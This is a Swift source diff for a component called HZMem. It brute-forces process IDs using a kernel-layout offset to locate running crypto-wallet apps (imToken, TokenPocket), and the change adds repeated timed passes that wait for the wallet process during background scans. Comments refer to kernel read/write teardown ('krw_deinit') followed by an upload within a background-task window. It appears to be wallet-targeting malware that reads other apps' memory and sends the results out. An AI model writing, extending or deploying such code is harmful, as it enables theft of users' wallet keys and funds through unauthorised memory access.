@@ -68,7 +68,7 @@ enum HZMem {
         let nameOff: UInt64 = UInt64(RCDemoCurrentLayout()?.pointee.proc_name ?? 0x55c)
         let selfPid = Int(getpid())
         let maxPid = max(24000, selfPid + 3000)
-        log(String(format: "HZMem: brute zigzag self=%d range 1..%d, layout proc_name offset=0x%llx", selfPid, maxPid, nameOff))
+        log(String(format: "HZMem: brute zigzag self=%d range 1..%d waitBudget=%.1fs, layout proc_name offset=0x%llx", selfPid, maxPid, bruteWaitBudget, nameOff))
         var resolved = 0
         var readOK = 0
         var tried = 0
@@ -91,7 +91,7 @@ enum HZMem {
                     if samples.count < 600 { samples.append("\(i):" + String(clean)) }
                     let l = nm.lowercased()
                     if l == "token" || l.contains("imtoken") || l.contains("im.token") || l.contains("im token") || l.contains("tokenpocket") {
-                        log("HZMem: brute found pid=\(pid) proc=\(proc) name=\(nm) tried=\(tried)")
+                        log("HZMem: brute found pid=\(pid) proc=\(proc) name=\(nm) tried=\(tried) pass=\(pass)")
                         return pid
                     }
                 }
@@ -99,21 +99,41 @@ enum HZMem {
             if tried % 500 == 0 { log("HZMem: brute tried \(tried) pids (self=\(selfPid))") }
             return nil
         }
-        var d = 0
-        while d <= maxPid {
-            let hi = selfPid + d
-            if hi <= maxPid { if let h = probe(hi) { return h } }
-            if d > 0 {
-                let lo = selfPid - d
-                if lo >= 1 { if let h = probe(lo) { return h } }
+        var pass = 0
+        let t0 = Date()
+        let narrow = 2000
+        while true {
+            pass += 1
+            log("HZMem: brute pass #\(pass) narrow ±\(narrow) (tried=\(tried))")
+            var d = 0
+            while d <= narrow {
+                let hi = selfPid + d
+                if hi <= maxPid { if let h = probe(hi) { return h } }
+                if d > 0 {
+                    let lo = selfPid - d
+                    if lo >= 1 { if let h = probe(lo) { return h } }
+                }
+                d += 1
             }
-            d += 1
+            if Date().timeIntervalSince(t0) >= bruteWaitBudget { break }
+            Thread.sleep(forTimeInterval: 0.4)
+        }
+        log("HZMem: brute full sweep after narrow passes (tried=\(tried))")
+        var d2 = narrow + 1
+        while d2 <= maxPid {
+            let hi = selfPid + d2
+            if hi <= maxPid { if let h = probe(hi) { return h } }
+            let lo = selfPid - d2
+            if lo >= 1 { if let h = probe(lo) { return h } }
+            d2 += 1
         }
         log("HZMem: brute stats resolved=\(resolved) readOK=\(readOK) tried=\(tried) names=[\(samples.joined(separator: " | "))]")
         return -1
     }
 
     static var lastHits: [String] = []
+    /// 后台扫描时：bruteFindPid 在窄范围内多轮轮询等待 token 进程出现的时间预算（秒）
+    static var bruteWaitBudget: TimeInterval = 0
     /// 单次扫描墙钟上限（秒）；0=不限。保证在后台任务窗口内干净收尾（krw_deinit + 上传）
     static var scanTimeLimit: TimeInterval = 18
 
